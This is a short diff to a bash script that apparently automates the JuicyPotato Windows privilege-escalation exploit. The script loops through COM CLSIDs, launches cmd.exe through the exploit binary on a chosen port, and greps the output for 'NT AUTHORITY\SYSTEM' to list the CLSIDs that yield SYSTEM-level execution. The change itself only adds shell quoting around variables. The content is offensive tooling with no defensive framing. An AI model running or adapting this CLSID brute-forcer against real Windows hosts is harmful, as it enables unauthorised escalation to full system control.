@@ -29,7 +29,7 @@ WORKING=()
 for CLSID in "${CLSIDS[@]}"; do
     echo "[*] Testing CLSID: $CLSID"
     
-    OUTPUT=$($JP_PATH -t * -p "C:\Windows\System32\cmd.exe" -a "/c exit" -l $PORT -c $CLSID 2>&1)
+    OUTPUT=$("$JP_PATH" -t * -p "C:\Windows\System32\cmd.exe" -a "/c exit" -l "$PORT" -c "$CLSID" 2>&1)
     
     if echo "$OUTPUT" | grep -q "NT AUTHORITY\\SYSTEM\|CreateProcessWithTokenW OK"; then
         echo "[+] WORKING: $CLSID"
